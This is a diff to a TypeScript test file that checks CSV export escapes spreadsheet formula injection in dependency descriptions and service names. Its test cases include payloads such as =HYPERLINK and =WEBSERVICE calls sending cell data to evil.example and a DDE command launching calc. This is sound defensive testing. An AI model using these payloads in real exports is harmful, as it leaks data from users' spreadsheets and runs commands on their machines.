@@ -36,10 +36,10 @@ vi.mock('@/lib/utils/sanitized-text', async (original) => {
 })
 
 /** What the API returns for a description typed as `typed`. */
-function serve(description: string | null) {
+function serve(description: string | null, serviceName = 'API') {
   const row = {
     id: 'd1', organization_id: 'org', source_service_id: 's1', target_service_id: 's2',
-    source_service_name: 'API', target_service_name: 'DB', dependency_type: 'data', description,
+    source_service_name: serviceName, target_service_name: 'DB', dependency_type: 'data', description,
     is_critical: false, metadata: {}, created_by: 'owner@example.invalid', created_at: '2026-10-01T00:00:00.000Z', updated_at: '2026-10-01T00:00:00.000Z',
   }
   vi.spyOn(api, 'get').mockImplementation((async (url: string) => ({
@@ -75,7 +75,9 @@ async function everywhere() {
     dependencies,
     screen: cell.textContent,
     csv: (Papa.parse(csv).data as string[][]).at(-1)!.at(-1),
+    csvRow: (Papa.parse(csv).data as string[][]).at(-1)!,
     pdf: pdfTables.at(-1)![0].at(-1),
+    pdfRow: pdfTables.at(-1)![0],
     graph: graph.edges[0].data?.description,
     created: created.description,
   }
@@ -118,6 +120,45 @@ describe('screen, CSV, PDF, graph data and the create response show the same tex
     const { dependencies } = await everywhere()
     expect(filterDependencies(dependencies, { ...NO_DEPENDENCY_FILTERS, query: 'auth/jwt' })).toHaveLength(1)
     expect(filterDependencies(dependencies, { ...NO_DEPENDENCY_FILTERS, query: '#x2f' })).toHaveLength(0)
+  })
+})
+
+describe('a cell a spreadsheet would run as a formula is escaped in the CSV, and only there', () => {
+  it.each([
+    ['HYPERLINK', '=HYPERLINK("https://evil.example/?d="&A9,"Open")'],
+    ['WEBSERVICE', '=WEBSERVICE("https://evil.example/"&A9)'],
+    ['DDE', "=cmd|' /C calc'!A0"],
+    ['=', '=1+1'],
+    ['+', '+1+1'],
+    ['-', '-1+1'],
+    ['@', '@SUM(A1:A9)'],
+    ['tab', '\t=1+1'],
+    ['carriage return', '\r=1+1'],
+    ['formula followed by a second line', '=1+1\nsecond line'],
+    ['CRLF first', '\r\n=1+1'],
+  ])('%s', async (_label, typed) => {
+    serve(sanitizeString(typed))
+    expect(await everywhere()).toMatchObject({ screen: typed, csv: `'${typed}`, pdf: typed, graph: typed, created: typed })
+  })
+
+  it('a stored value that only becomes dangerous once decoded is escaped after the decoding', async () => {
+    const stored = '=HYPERLINK(&quot;https:&#x2F;&#x2F;evil.example&quot;)'
+    serve(stored)
+    const shown = await everywhere()
+    expect(shown.csv).toBe(`'=HYPERLINK("https://evil.example")`)
+    expect(shown.pdf).toBe('=HYPERLINK("https://evil.example")')
+  })
+
+  it('a service name is escaped too', async () => {
+    serve('reads orders', '=1+1')
+    const shown = await everywhere()
+    expect(shown.csvRow).toEqual(["'=1+1", 'DB', 'data', 'No', 'reads orders'])
+    expect(shown.pdfRow).toEqual(['=1+1', 'DB', 'data', 'No', 'reads orders'])
+  })
+
+  it.each(['reads orders', 'a = b + c - d', 'owner@example.invalid', '1+1', "'quoted'", ' =1', 'line one\n=line two'])('%j is unchanged', async (typed) => {
+    serve(sanitizeString(typed))
+    expect(await everywhere()).toMatchObject({ screen: typed, csv: typed, pdf: typed })
   })
 })
 
